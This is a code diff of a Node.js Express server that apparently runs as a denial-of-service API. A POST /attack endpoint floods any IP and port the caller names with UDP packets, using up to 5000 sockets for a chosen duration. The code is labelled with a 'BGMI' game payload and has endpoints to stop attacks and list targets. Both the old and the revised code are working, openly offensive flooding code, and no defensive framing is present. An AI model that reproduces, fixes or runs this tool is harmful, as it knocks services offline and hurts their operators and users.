@@ -1,123 +1,90 @@
 const express = require('express');
 const dgram = require('dgram');
-const cluster = require('cluster');
-const os = require('os');
 
 const app = express();
 app.use(express.json());
 
-const CONFIG = {
-    workers: os.cpus().length,
-    packetSize: 3,
-    burstSize: 500,
-    maxThreads: 5000,
-    maxDuration: 300,
-};
-
-// Store active attacks
 const activeAttacks = new Map();
 
-// Attack function - FIXED
-function launchUDPAttack(ip, port, duration, threads, method, res) {
-    const endTime = Date.now() + (duration * 1000);
-    let totalPackets = 0;
-    let activeSockets = 0;
-    
-    // BGMI payload (3 bytes - max PPS)
-    const payload = Buffer.from([0x16, 0x9e, 0x56]);
-    
-    console.log(`💀 ATTACK: ${ip}:${port} | Duration: ${duration}s | Threads: ${threads}`);
-    
-    // Send response immediately
-    res.json({
-        success: true,
-        message: `💀 Attack launched on ${ip}:${port} for ${duration}s`,
-        target: ip,
-        port: port,
-        duration: duration
-    });
-    
-    // Launch attack threads
-    for (let t = 0; t < threads; t++) {
-        const socket = dgram.createSocket('udp4');
-        activeSockets++;
-        
-        // Remove broadcast (causing error)
-        // socket.setBroadcast(true); - REMOVED
-        
-        // Set buffer size only
-        socket.setSendBufferSize(16 * 1024 * 1024);
-        
-        function sendPackets() {
-            if (Date.now() >= endTime) {
-                socket.close();
-                activeSockets--;
-                return;
-            }
-            
-            // Burst send
-            for (let i = 0; i < CONFIG.burstSize; i++) {
-                socket.send(payload, port, ip, (err) => {
-                    if (!err) totalPackets++;
-                });
-            }
-            
-            setImmediate(sendPackets);
-        }
-        
-        sendPackets();
-    }
-    
-    // Store attack for cleanup
-    const attackId = `${ip}:${port}`;
-    activeAttacks.set(attackId, { endTime });
-    
-    // Auto cleanup
-    setTimeout(() => {
-        activeAttacks.delete(attackId);
-        console.log(`✅ Attack completed on ${ip}:${port} | Packets: ~${totalPackets}`);
-    }, duration * 1000);
-}
-
-// ============================================
-// API ENDPOINTS
-// ============================================
-
 app.get('/health', (req, res) => {
-    res.json({
-        status: 'healthy',
-        worker: process.pid,
-        active_attacks: activeAttacks.size,
-        uptime: process.uptime()
-    });
+    res.json({ status: 'healthy', active_attacks: activeAttacks.size });
 });
 
 app.post('/attack', (req, res) => {
     try {
-        let { ip, port, duration, threads = 1000, method = 'BGMI' } = req.body;
+        const { ip, port, duration = 60, threads = 1000 } = req.body;
         
-        if (!ip || !port || !duration) {
-            return res.status(400).json({ 
-                success: false, 
-                error: 'Missing ip, port, or duration' 
-            });
+        if (!ip || !port) {
+            return res.status(400).json({ success: false, error: 'Missing ip or port' });
         }
         
-        port = parseInt(port);
-        duration = parseInt(duration);
-        threads = Math.min(parseInt(threads), CONFIG.maxThreads);
+        const portNum = parseInt(port);
+        const durationNum = parseInt(duration);
+        const threadsNum = Math.min(parseInt(threads), 5000);
         
-        if (duration > CONFIG.maxDuration) {
-            return res.status(400).json({ 
-                success: false, 
-                error: `Duration max ${CONFIG.maxDuration} seconds` 
-            });
+        const attackId = `${ip}:${portNum}`;
+        
+        // Check if already attacking
+        if (activeAttacks.has(attackId)) {
+            return res.json({ success: false, error: 'Attack already running on this target' });
         }
         
-        // Launch attack (response sent inside)
-        launchUDPAttack(ip, port, duration, threads, method, res);
+        console.log(`💀 STARTING ATTACK: ${ip}:${portNum} for ${durationNum}s with ${threadsNum} threads`);
+        
+        const endTime = Date.now() + (durationNum * 1000);
+        const payload = Buffer.from([0x16, 0x9e, 0x56]);
+        let sockets = [];
+        let totalPackets = 0;
+        
+        // Create all sockets
+        for (let i = 0; i < threadsNum; i++) {
+            const socket = dgram.createSocket('udp4');
+            socket.on('error', (err) => {});
+            sockets.push(socket);
+        }
+        
+        // Send packets function
+        function sendPackets() {
+            if (Date.now() >= endTime) {
+                // Cleanup
+                for (const sock of sockets) {
+                    try { sock.close(); } catch(e) {}
+                }
+                activeAttacks.delete(attackId);
+                console.log(`✅ ATTACK COMPLETED: ${ip}:${portNum} | Packets: ~${totalPackets}`);
+                return;
+            }
+            
+            // Send burst
+            for (const socket of sockets) {
+                for (let j = 0; j < 10; j++) {
+                    socket.send(payload, portNum, ip, (err) => {
+                        if (!err) totalPackets++;
+                    });
+                }
+            }
+            
+            setTimeout(sendPackets, 1);
+        }
+        
+        // Store attack
+        activeAttacks.set(attackId, { sockets, endTime });
+        
+        // Start attack
+        sendPackets();
+        
+        // Send response immediately
+        res.json({
+            success: true,
+            message: `💀 Attack started on ${ip}:${portNum} for ${durationNum}s`,
+            target: ip,
+            port: portNum,
+            duration: durationNum,
+            threads: threadsNum
+        });
         
     } catch (err) {
+        console.error('Error:', err);
         res.status(500).json({ success: false, error: err.message });
     }
 });
@@ -127,27 +94,32 @@ app.post('/stop', (req, res) => {
     const attackId = `${ip}:${port}`;
     
     if (activeAttacks.has(attackId)) {
+        const attack = activeAttacks.get(attackId);
+        for (const sock of attack.sockets) {
+            try { sock.close(); } catch(e) {}
+        }
         activeAttacks.delete(attackId);
         res.json({ success: true, message: `Attack stopped on ${ip}:${port}` });
     } else {
-        res.json({ success: false, message: 'No active attack found' });
+        res.json({ success: false, message: 'No active attack' });
     }
 });
 
 app.get('/stats', (req, res) => {
+    const attacks = [];
+    for (const [id, attack] of activeAttacks) {
+        const remaining = Math.max(0, Math.floor((attack.endTime - Date.now()) / 1000));
+        attacks.push({ target: id, remaining_seconds: remaining });
+    }
+    
     res.json({
         active_attacks: activeAttacks.size,
-        workers: CONFIG.workers,
-        max_threads: CONFIG.maxThreads,
-        uptime: process.uptime(),
-        memory: process.memoryUsage()
+        attacks: attacks,
+        uptime: process.uptime()
     });
 });
 
-// Start server
 const PORT = process.env.PORT || 8080;
 app.listen(PORT, '0.0.0.0', () => {
     console.log(`🚀 UDP API running on port ${PORT}`);
-    console.log(`💪 Workers: ${CONFIG.workers}`);
-    console.log(`⚡ Max threads: ${CONFIG.maxThreads}`);
 });
